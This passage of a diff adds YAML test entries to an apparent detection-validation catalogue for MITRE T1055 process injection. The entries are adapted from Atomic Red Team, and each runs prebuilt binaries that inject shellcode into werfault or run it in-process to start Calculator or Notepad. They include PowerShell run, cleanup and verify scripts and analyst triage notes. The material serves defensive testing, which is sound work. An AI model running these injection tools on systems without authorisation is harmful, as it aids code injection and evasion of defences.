+        ProcessAccess with 0x1F0FFF or 0x143A), VirtualAllocEx/WriteProcessMemory/NtMapViewOfSection telemetry from
+        EDR, executable memory that is not backed by a file, and benign host processes (werfault, notepad, rundll32)
+        suddenly starting other programs such as calc.exe.
+      false_positives: Debuggers, security products, accessibility and game overlay software legitimately open other
+        processes; check the source process and its signer.
+    references:
+      - https://attack.mitre.org/techniques/T1055/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1055/T1055.yaml
+
+  - id: 71e314ef-2df8-413c-82b4-95a9ad510986
+    name: Shellcode injected into werfault with native API calls (Go)
+    description: Same as the CreateRemoteThread test, but calling the Nt* functions in ntdll directly instead of the
+      kernel32 wrappers; the shellcode starts Calculator.
+    source:
+      type: art
+      art_guid: 2a4ab5c1-97ad-4d6d-b5d3-13f3a6c94e39
+      art_name: Remote Process Injection with Go using CreateRemoteThread WinAPI (Natively)
+      changes: The program is ART's prebuilt test binary from the hash-pinned manifest (ART runs it from its own folder);
+        processes of the kinds it starts or injects into that were running before are recorded and only new ones are
+        stopped in cleanup, which is verified (ART stops every process of that name); success checks the program reported
+        the remote thread was created.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    input_arguments:
+      spawn_process_path:
+        description: Program started as the injection target.
+        type: string
+        default: C:\Windows\System32\werfault.exe
+    dependencies:
+      - tool: art-t1055-createremotethreadnative
+    execute:
+      shell: powershell
+      command: |
+        Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc','notepad','werfault','rundll32' -ErrorAction SilentlyContinue | Select-Object -ExpandProperty Id | Set-Content "$env:TEMP\simtest-T1055-art-t1055-createremotethreadnative-before.txt"
+        $process = Start-Process "#{spawn_process_path}" -PassThru
+        Start-Sleep -Seconds 1
+        $out = & "#{tool:art-t1055-createremotethreadnative}" -pid $process.Id -debug 2>&1 | Out-String
+        Write-Output $out
+        if ($LASTEXITCODE -ne 0 -or $out -notmatch "Successfully create a remote thread") { exit 1 }
+        exit 0
+    success_criteria: The program reports a thread was created in the target process.
+    cleanup:
+      shell: powershell
+      command: |
+        Start-Sleep -Seconds 2
+        $before = @(Get-Content "$env:TEMP\simtest-T1055-art-t1055-createremotethreadnative-before.txt" -ErrorAction SilentlyContinue)
+        @(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc','notepad','werfault','rundll32' -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id }) | Stop-Process -Force -ErrorAction SilentlyContinue
+      verify: |
+        $f = "$env:TEMP\simtest-T1055-art-t1055-createremotethreadnative-before.txt"
+        if (-not (Test-Path $f)) { exit 0 }
+        $before = @(Get-Content $f)
+        if (@(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc','notepad','werfault','rundll32' -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id }).Count -gt 0) { exit 1 }
+        Remove-Item $f -Force
+        exit 0
+    analyst_notes:
+      triage: Cross-process handle opens with write or create-thread rights (Sysmon 8 CreateRemoteThread, Sysmon 10
+        ProcessAccess with 0x1F0FFF or 0x143A), VirtualAllocEx/WriteProcessMemory/NtMapViewOfSection telemetry from
+        EDR, executable memory that is not backed by a file, and benign host processes (werfault, notepad, rundll32)
+        suddenly starting other programs such as calc.exe.
+      false_positives: Debuggers, security products, accessibility and game overlay software legitimately open other
+        processes; check the source process and its signer.
+    references:
+      - https://attack.mitre.org/techniques/T1055/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1055/T1055.yaml
+
+  - id: 0ac71421-62f6-4916-9488-31bf9fc3f4a9
+    name: Shellcode run in-process with CreateThread (Go)
+    description: Runs ART's Go program that copies shellcode into its own executable memory and runs it with CreateThread;
+      the shellcode starts Calculator.
+    source:
+      type: art
+      art_guid: 2871ed59-3837-4a52-9107-99500ebc87cb
+      art_name: Process Injection with Go using CreateThread WinAPI
+      changes: The program is ART's prebuilt test binary from the hash-pinned manifest (ART runs it from its own folder);
+        processes of the kinds it starts or injects into that were running before are recorded and only new ones are
+        stopped in cleanup, which is verified (ART stops every process of that name); success checks the program reported
+        its shellcode ran.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: very-common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    dependencies:
+      - tool: art-t1055-createthread
+    execute:
+      shell: powershell
+      command: |
+        Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc','notepad','werfault','rundll32' -ErrorAction SilentlyContinue | Select-Object -ExpandProperty Id | Set-Content "$env:TEMP\simtest-T1055-art-t1055-createthread-before.txt"
+        $out = & "#{tool:art-t1055-createthread}" -debug 2>&1 | Out-String
+        Write-Output $out
+        if ($LASTEXITCODE -ne 0 -or $out -notmatch "Shellcode Executed") { exit 1 }
+        exit 0
+    success_criteria: The program reports that its shellcode (which starts Calculator) ran.
+    cleanup:
+      shell: powershell
+      command: |
+        Start-Sleep -Seconds 2
+        $before = @(Get-Content "$env:TEMP\simtest-T1055-art-t1055-createthread-before.txt" -ErrorAction SilentlyContinue)
+        @(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc','notepad','werfault','rundll32' -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id }) | Stop-Process -Force -ErrorAction SilentlyContinue
+      verify: |
+        $f = "$env:TEMP\simtest-T1055-art-t1055-createthread-before.txt"
+        if (-not (Test-Path $f)) { exit 0 }
+        $before = @(Get-Content $f)
+        if (@(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc','notepad','werfault','rundll32' -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id }).Count -gt 0) { exit 1 }
+        Remove-Item $f -Force
+        exit 0
+    analyst_notes:
+      triage: Cross-process handle opens with write or create-thread rights (Sysmon 8 CreateRemoteThread, Sysmon 10
+        ProcessAccess with 0x1F0FFF or 0x143A), VirtualAllocEx/WriteProcessMemory/NtMapViewOfSection telemetry from
+        EDR, executable memory that is not backed by a file, and benign host processes (werfault, notepad, rundll32)
+        suddenly starting other programs such as calc.exe.
+      false_positives: Debuggers, security products, accessibility and game overlay software legitimately open other
+        processes; check the source process and its signer.
+    references:
+      - https://attack.mitre.org/techniques/T1055/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1055/T1055.yaml
+
+  - id: b84b2aca-2d93-4423-b8fb-118629d2391e
+    name: Shellcode run in-process with native API calls (Go)
+    description: Same as the CreateThread test, but calling NtAllocateVirtualMemory, NtProtectVirtualMemory and NtCreateThreadEx
+      in ntdll directly; the shellcode starts Calculator.
+    source:
+      type: art
+      art_guid: 2a3c7035-d14f-467a-af94-933e49fe6786
+      art_name: Process Injection with Go using CreateThread WinAPI (Natively)
+      changes: The program is ART's prebuilt test binary from the hash-pinned manifest (ART runs it from its own folder);
+        processes of the kinds it starts or injects into that were running before are recorded and only new ones are
+        stopped in cleanup, which is verified (ART stops every process of that name); success checks the program reported
+        its shellcode ran.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    dependencies:
+      - tool: art-t1055-createthreadnative
+    execute:
+      shell: powershell
+      command: |
+        Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc','notepad','werfault','rundll32' -ErrorAction SilentlyContinue | Select-Object -ExpandProperty Id | Set-Content "$env:TEMP\simtest-T1055-art-t1055-createthreadnative-before.txt"
+        $out = & "#{tool:art-t1055-createthreadnative}" -debug 2>&1 | Out-String
+        Write-Output $out
+        if ($LASTEXITCODE -ne 0 -or $out -notmatch "Shellcode Executed") { exit 1 }
+        exit 0
+    success_criteria: The program reports that its shellcode (which starts Calculator) ran.
+    cleanup:
+      shell: powershell
+      command: |
+        Start-Sleep -Seconds 2
+        $before = @(Get-Content "$env:TEMP\simtest-T1055-art-t1055-createthreadnative-before.txt" -ErrorAction SilentlyContinue)
+        @(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc','notepad','werfault','rundll32' -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id }) | Stop-Process -Force -ErrorAction SilentlyContinue
+      verify: |
+        $f = "$env:TEMP\simtest-T1055-art-t1055-createthreadnative-before.txt"
+        if (-not (Test-Path $f)) { exit 0 }
+        $before = @(Get-Content $f)
+        if (@(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc','notepad','werfault','rundll32' -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id }).Count -gt 0) { exit 1 }
+        Remove-Item $f -Force
+        exit 0
+    analyst_notes:
+      triage: Cross-process handle opens with write or create-thread rights (Sysmon 8 CreateRemoteThread, Sysmon 10
+        ProcessAccess with 0x1F0FFF or 0x143A), VirtualAllocEx/WriteProcessMemory/NtMapViewOfSection telemetry from
+        EDR, executable memory that is not backed by a file, and benign host processes (werfault, notepad, rundll32)
+        suddenly starting other programs such as calc.exe.
+      false_positives: Debuggers, security products, accessibility and game overlay software legitimately open other
+        processes; check the source process and its signer.
+    references:
+      - https://attack.mitre.org/techniques/T1055/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1055/T1055.yaml
+
+  - id: 994b0479-d4a0-4658-a51f-09db20cf539d
+    name: Shellcode decoded from UUIDs and run by a C program (uuid_injection)
+    description: Runs ART's uuid_injection, a C program that rebuilds shellcode from UUID strings and runs it; the
+      shellcode starts Notepad.
+    source:
+      type: art
+      art_guid: 0128e48e-8c1a-433a-a11a-a5304734f1e1
+      art_name: UUID custom process Injection
+      changes: The program is ART's prebuilt test binary from the hash-pinned manifest (ART runs it from its own folder);
+        processes of the kinds it starts or injects into that were running before are recorded and only new ones are
+        stopped in cleanup, which is verified (ART stops every process of that name); its output is captured so success
+        can check it reported the code ran; the program is stopped if it is still running after ten seconds.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    dependencies:
+      - tool: art-t1055-uuid-injection
+    execute:
+      shell: powershell
+      command: |
+        Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc','notepad','werfault','rundll32' -ErrorAction SilentlyContinue | Select-Object -ExpandProperty Id | Set-Content "$env:TEMP\simtest-T1055-uuid-before.txt"
+        $p = Start-Process "#{tool:art-t1055-uuid-injection}" -PassThru -RedirectStandardOutput "$env:TEMP\simtest-T1055-uuid.out" -WindowStyle Hidden
+        $p | Wait-Process -Timeout 10 -ErrorAction SilentlyContinue
+        if (-not $p.HasExited) { Stop-Process -Id $p.Id -Force }
+        $out = Get-Content "$env:TEMP\simtest-T1055-uuid.out" -Raw -ErrorAction SilentlyContinue
+        Write-Output ($out | Select-Object -Last 1)
+        $before = @(Get-Content "$env:TEMP\simtest-T1055-uuid-before.txt")
+        if ($out -notmatch 'Magiccode executed' -and @(Get-Process -Name 'notepad' -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id }).Count -eq 0) { exit 1 }
+        exit 0
+    success_criteria: The program reports 'Magiccode executed' and Notepad starts.
+    cleanup:
+      shell: powershell
+      command: |
+        Start-Sleep -Seconds 2
+        $before = @(Get-Content "$env:TEMP\simtest-T1055-uuid-before.txt" -ErrorAction SilentlyContinue)
+        @(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc','notepad','werfault','rundll32' -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id }) | Stop-Process -Force -ErrorAction SilentlyContinue
+        Remove-Item "$env:TEMP\simtest-T1055-uuid.out" -Force -ErrorAction SilentlyContinue
+      verify: |
+        $f = "$env:TEMP\simtest-T1055-uuid-before.txt"
+        if (-not (Test-Path $f)) { exit 0 }
+        $before = @(Get-Content $f)
+        if (@(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc','notepad','werfault','rundll32' -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id }).Count -gt 0) { exit 1 }
+        Remove-Item $f -Force
+        exit 0
+    analyst_notes:
+      triage: Cross-process handle opens with write or create-thread rights (Sysmon 8 CreateRemoteThread, Sysmon 10
+        ProcessAccess with 0x1F0FFF or 0x143A), VirtualAllocEx/WriteProcessMemory/NtMapViewOfSection telemetry from
+        EDR, executable memory that is not backed by a file, and benign host processes (werfault, notepad, rundll32)
+        suddenly starting other programs such as calc.exe.
+      false_positives: Debuggers, security products, accessibility and game overlay software legitimately open other
+        processes; check the source process and its signer.
+    references:
+      - https://attack.mitre.org/techniques/T1055/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1055/T1055.yaml
